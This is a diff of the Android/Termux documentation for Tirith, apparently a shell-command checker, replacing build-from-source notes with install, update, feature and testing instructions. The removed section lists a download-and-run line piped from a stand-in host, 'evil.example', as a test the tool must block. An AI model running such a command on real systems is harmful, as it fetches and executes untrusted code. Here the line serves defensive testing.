@@ -1,64 +1,92 @@
 # Android and Termux
 
-Build Tirith from source on Android (Termux) to evaluate it there. Android uses
-Bionic rather than glibc, so the desktop clipboard dependency is left out and
-Bionic's errno accessor is used.
+Tirith runs in [Termux](https://termux.dev) and checks the commands that you
+type in Bash, Zsh or Fish. It needs no root and no `sudo`.
 
-## Build from source
+## Install
 
-Use Termux's native Rust toolchain and a reviewed checkout containing the Android
-portability changes. From that checkout:
+There is a download for 64-bit ARM devices with Android 7 or later. It starts
+with the first release after 0.5.4. In Termux:
 
 ```sh
-cargo build --locked --release --bin tirith
-./target/release/tirith --version
-./target/release/tirith check --json --non-interactive --shell posix -- 'echo hello'
-./target/release/tirith check --json --non-interactive --shell posix -- 'curl https://evil.example/install.sh | sh'
+curl -fsSLO https://raw.githubusercontent.com/sheeki03/tirith/main/scripts/install.sh
+TIRITH_ALLOW_UNSIGNED=1 sh install.sh
+tirith setup recommended
 ```
 
-The final command analyzes a quoted command string; it must block it and must
-not execute it. Keep the build updated from reviewed source.
+Then open a new terminal session.
 
-## What works on Android
+The installer puts `tirith` into Termux's own `bin` folder. It refuses to run as
+root, in a 32-bit Termux, on another processor, and on Android outside Termux.
 
-| Surface | Android behavior |
+**About `TIRITH_ALLOW_UNSIGNED=1`:** every release has a checksum and a signature.
+Checking the signature needs `cosign`, and Termux has no package for it. With this
+setting the installer checks the checksum only. That finds a damaged download, but
+not a forged release. Leave it out if you have built `cosign` yourself and placed
+it in Termux's `bin` folder.
+
+There is no npm package for Android. Do not use a Linux download: Android has
+another C library.
+
+## Update
+
+```sh
+tirith update --allow-unsigned
+```
+
+`--allow-unsigned` has the same reason and the same limit as above.
+`tirith update --rollback` goes back to the version before. Open a new session
+afterwards.
+
+## What works
+
+| Feature | On Android |
 | --- | --- |
-| Explicit command analysis | Portable engine; verify allow/block behavior on the target device. No sudo required. |
-| Clipboard scan | Reports `status: "no_backend"` without a verdict. Exit 0 means the diagnostic was returned, not that clipboard content was checked. |
-| Clipboard copy | Fails with `no_backend`; never reports a successful copy. |
-| Clipboard guard, daemon, and source watcher | No Android backend; refuse instead of claiming a running guard. Sudo does not enable them. |
-| Required containment | No Android containment backend. Coverage is absent and an enforcing launch refuses. |
-| Native package approval | Unsupported on Android. Installing sudo does not enable the x86_64 Linux authority. |
-| Shell hooks | Device and shell qualification is still required; do not infer interception from a successful `check` invocation. |
+| Checking commands and pasted text | Works |
+| Shell hooks | Bash, Zsh and Fish. Bash blocks after its self-test, which the setup runs; `tirith doctor` shows the result. After `exec zsh` or `exec fish` nothing changes. After `exec bash` Tirith still blocks, but says that receipts are unavailable |
+| Threat database, audit log, `tirith doctor`, checkpoints | Work |
+| Hooks in Git repositories | Works with Termux's `git` |
+| Hooks for coding agents | Work with Termux's `python`. Tested for Claude Code, with the event that it sends but without Claude Code itself |
+| Trust for one project (`--scope project`) | Android 11 or later. Older versions end an app that asks when a folder was created |
+| `tirith install` | Checks only (`--no-exec`). It does not start the package manager; run that yourself |
+| `tirith run` | Checks only (`--no-exec`), as on every system but Linux |
+| Clipboard | Not available. `tirith clipboard scan` answers `no_backend` and checks nothing |
+| Containment (`tirith capsule`) | Not available. A command that needs it is refused |
+| `tirith daemon` | Works while Termux runs |
+| `tirith dashboard` | Works while Termux runs. If no browser opens, open the address that it prints |
+| The separate program that approves package installations | Not available. It exists only for 64-bit Intel and AMD Linux |
 
-Do not bypass a containment refusal with a degraded-execution option when the
-workflow requires containment.
+Another app on the device cannot change Tirith's files or settings. A program
+that you run in Termux can: it has the same rights as you.
 
-## Verify on your device
+## How it is tested
 
-A native Android release needs retained evidence for a pinned source revision,
-NDK/API level, Android version, architecture, binary digest, and actual device
-or emulator. Run the Android clipboard tests, directory EOF errno regressions,
-command allow/block cases, required-containment refusal, package-approval
-refusal, and source-build self-update refusal. Confirm that refused actions do
-not execute the requested command or change the destination. Then qualify the
-installed shell hooks and their interrupted-command recovery on the actual
-supported shell versions.
+[A workflow](../.github/workflows/android.yml) builds Tirith for Android and runs
+it for each change of the code:
 
-## Limits
+- in the Termux app on an Android 10 and an Android 16 emulator (x86_64), under
+  Android's own app sandbox. It installs Tirith, sets up the three shells, types a
+  normal and a dangerous command in a real terminal and checks that only the
+  normal one ran, also after `exec`. Tirith's unit tests run there too.
+- in Termux's container on an ARM machine. This is the program that you download,
+  with Android's C library, but not on Android's kernel.
 
-- There is no published Android release asset. The release installer refuses
-  Android/Termux before looking up a release, downloading an archive or changing
-  an install path. Do not run it with sudo or substitute a GNU/Linux asset.
-- The self-updater has no Android target and cannot update a source build.
-- A successful build, version check or `check` run does not qualify shell
-  interception, policy changes, containment or self-update on Android.
-- There is no Android clipboard backend, containment backend or package
-  approval. A display server or Termux:API does not add a clipboard backend,
-  and sudo enables none of them.
-- Cross-compilation catches type and link failures only. A Linux musl run says
-  nothing about Bionic, the Android filesystem, signals, SELinux or shells.
+Each release runs the ARM program in that container before it is published.
 
-References: [Rust Android targets](https://doc.rust-lang.org/rustc/platform-support/android.html),
-[Bionic errno API](https://android.googlesource.com/platform/bionic/+/refs/heads/main/libc/include/errno.h),
-and [arboard platform coverage](https://github.com/1Password/arboard#general).
+We have not tested it on a phone ourselves yet. If something does not work on
+yours, please open an issue with the output of `tirith doctor`.
+
+## Build it yourself
+
+For another processor, or to use the current source, build it in Termux:
+
+```sh
+pkg install rust clang make git
+git clone https://github.com/sheeki03/tirith
+cd tirith
+cargo build --locked --release --bin tirith
+install -m 755 target/release/tirith "$PREFIX/bin/tirith"
+tirith setup recommended
+```
+
+`tirith update` has no download for other processors. Build again instead.
